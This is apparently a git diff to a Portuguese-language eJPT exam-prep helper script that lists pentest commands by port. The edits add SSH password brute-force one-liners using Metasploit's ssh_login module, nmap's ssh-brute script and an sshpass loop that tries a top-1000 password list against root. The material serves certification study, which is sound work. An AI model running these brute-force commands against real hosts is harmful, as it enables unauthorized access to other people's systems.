@@ -19,6 +19,8 @@ from pathlib import Path
 EJPT = Path(__file__).resolve().parent
 WL = "/home/libertus/wordlists"
 VENV = "/home/libertus/venvs/pentest/bin"
+HOME = str(Path.home())
+EJPT_WL = str(EJPT / "wordlists")   # arquivos smb/ssh-brute TÊM que estar fora de /tmp
 
 CENARIOS = {
     "445": ("SMB / MS17-010 (o mais cobrado)", [
@@ -43,8 +45,11 @@ CENARIOS = {
     "22": ("SSH", [
         "nmap -p22 -sV --script ssh-auth-methods IP",
         "ssh usuario@IP        # REUSAR credencial achada antes de brutar",
+        f"MSF (abre sessão, melhor): msfconsole -q -x \"use auxiliary/scanner/ssh/ssh_login; set RHOSTS IP; set USERNAME root; set PASS_FILE {WL}/pass/top10k.txt; set STOP_ON_SUCCESS true; set VERBOSE true; run; exit -y\"",
+        "# nmap ssh-brute (funciona no 7.993; arquivos TEM que estar em $HOME):",
+        f"nmap -p22 -Pn --script ssh-brute --script-args userdb={EJPT_WL}/ejpt_ssh_users.txt,passdb={EJPT_WL}/ejpt_ssh_pass.txt IP",
+        f"# sshpass em loop: while read p; do sshpass -p \"$p\" ssh -o ConnectTimeout=3 -o StrictHostKeyChecking=no root@IP id 2>/dev/null && echo \"SENHA: $p\" && break; done < {WL}/pass/top1000.txt",
         f"{VENV}/python {EJPT}/ssh_brute.py -t IP -p 22 -l root -P {WL}/pass/top10k.txt -T 4",
-        f"msfconsole -q -x \"use auxiliary/scanner/ssh/ssh_login; set RHOSTS IP; set USERNAME root; set PASS_FILE {WL}/pass/top10k.txt; set STOP_ON_SUCCESS true; set VERBOSE true; run; exit -y\"",
         "# hydra local NÃO tem SSH (compiled without LIBSSH). No Kali do exame tem.",
         "chmod 600 id_rsa && ssh -i id_rsa usuario@IP     # chave achada em FTP/web",
     ]),
